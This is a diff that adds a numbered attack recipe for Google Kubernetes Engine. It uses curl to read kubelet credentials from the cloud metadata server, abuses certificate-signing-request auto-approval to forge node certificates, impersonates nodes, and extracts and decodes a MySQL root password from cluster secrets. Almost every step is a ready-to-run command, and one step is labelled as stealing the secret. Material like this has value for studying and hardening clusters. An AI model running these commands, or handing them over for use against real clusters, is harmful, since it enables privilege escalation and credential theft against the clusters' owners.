@@ -1,0 +1,49 @@
+1. Retrieve KUBELET_CERT, KUBELET_KEY, CA_CERT from metadata:
+	curl -s -H 'Metadata-Flavor: Google' 'http://metadata.google.internal/computeMetadata/v1/instance/attributes/kube-env' | grep ^KUBELET_CERT | awk '{print $2}' | base64 -d > kubelet.crt
+	curl -s -H 'Metadata-Flavor: Google' 'http://metadata.google.internal/computeMetadata/v1/instance/attributes/kube-env' | grep ^KUBELET_KEY | awk '{print $2}' | base64 -d > kubelet.key
+	curl -s -H 'Metadata-Flavor: Google' 'http://metadata.google.internal/computeMetadata/v1/instance/attributes/kube-env' | grep ^CA_CERT | awk '{print $2}' | base64 -d > apiserver.crt
+
+2. Pick one of the listed CSR to retrieve the certificate:
+	kubectl --client-certificate kubelet.crt --client-key kubelet.key --certificate-authority apiserver.crt --server https://${KUBERNETES_PORT_443_TCP_ADDR} get certificatesigningrequests
+
+3. Create a node certificate:
+	kubectl --client-certificate kubelet.crt --client-key kubelet.key --certificate-authority apiserver.crt --server https://${KUBERNETES_PORT_443_TCP_ADDR} get certificatesigningrequests node-csr-xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx -o jsonpath='{.status.certificate}' | base64 -d > node.crt
+
+4. Retrieve the CN from the node certificate:
+	openssl x509 -in node.crt -text
+
+5. Create a new CSR using the CN obtained (or an arbitrary CN) and a generated key:
+	openssl req -nodes -newkey rsa:2048 -keyout k8shack.key -out k8shack.csr -subj "/O=system:nodes/CN=system:node:gke-clusterXX-default-pool-xxxxxx
+
+6. Submit the CSR to the API server for auto-approval:
+	cat <<EOF | kubectl --client-certificate kubelet.crt --client-key kubelet.key --certificate-authority apiserver.crt --server https://${KUBERNETES_PORT_443_TCP_ADDR} create -f -
+	apiVersion: certificates.k8s.io/v1beta1
+	kind: CertificateSigningRequest
+	metadata:
+	  name: node-csr-$(date +%s)
+	spec:
+	  groups:
+	  - system:nodes
+	  request: $(cat k8shack.csr | base64 | tr -d '\n')
+	  usages:
+	  - digital signature
+	  - key encipherment
+	  - client auth
+	EOF
+
+7. Retrieve the certificate:
+	kubectl --client-certificate kubelet.crt --client-key kubelet.key --certificate-authority apiserver.crt --server https://${KUBERNETES_PORT_443_TCP_ADDR} get csr node-csr-xxxxxxxxxx -o jsonpath='{.status.certificate}' | base64 -d > node2.crt
+
+8. List the available pods:
+	kubectl --client-certificate node2.crt --client-key k8shack.key --certificate-authority apiserver.crt --server https://${KUBERNETES_PORT_443_TCP_ADDR} get pods -o wide
+
+9. Identify a target (e.g. MySQL DB) and repeat step 5-7 to approve a new, or replace the node certificate, using the target CN.
+
+10. Find the secret from the pod spec:
+	kubectl --client-certificate node2.crt --client-key k8shack.key --certificate-authority apiserver.crt --server https://${KUBERNETES_PORT_443_TCP_ADDR} get pod xxxxxx-xxxxxxxxxxx-mysql-master-0 -o yaml
+
+11. Steal the MySQL secret (i.e. mysql-root-password):
+	kubectl --client-certificate node2.crt --client-key k8shack.key --certificate-authority apiserver.crt --server https://${KUBERNETES_PORT_443_TCP_ADDR} get secret xxxxxx-xxxxxxxxxxx-mysql -o yaml
+
+12. Base64 decode the password:
+	echo -n xxxxxxxxxxxxxxxx | base64 -d
